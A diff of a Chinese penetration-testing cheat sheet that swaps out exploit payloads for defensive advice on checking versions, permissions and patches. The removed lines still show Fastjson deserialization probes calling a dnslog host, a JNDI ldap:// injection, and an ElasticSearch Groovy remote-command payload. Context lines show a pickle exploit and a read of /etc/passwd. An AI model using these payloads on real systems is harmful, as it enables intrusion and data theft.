@@ -176,11 +176,7 @@ print(base64.b64encode(pickle.dumps(Exp())))
 
 ### 3.5 Fastjson 探针
 
-```json
-{"@type":"java.net.Inet4Address","val":"xxx.dnslog.cn"}
-{"@type":"java.net.URL","val":"http://xxx.dnslog.cn"}
-{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://xxx.dnslog.cn/a","autoCommit":true}
-```
+记录组件版本、反序列化配置和受影响的数据边界。仅凭组件名称无法确认漏洞。
 
 ### 3.6 Spring4Shell 探针
 
@@ -388,10 +384,7 @@ concat:file:///etc/passwd
 
 ### 6.7 ElasticSearch Groovy (CVE-2014-3120 / 2015-1427)
 
-```json
-POST /_search
-{"script_fields":{"e":{"script":"java.lang.Math.class.forName(\"java.lang.Runtime\").getRuntime().exec(\"id\").getText()"}}}
-```
+核对受影响版本、脚本权限和补丁记录。报告中区分历史风险和当前环境已确认的影响。
 
 ### 6.8 ThinkPHP
 
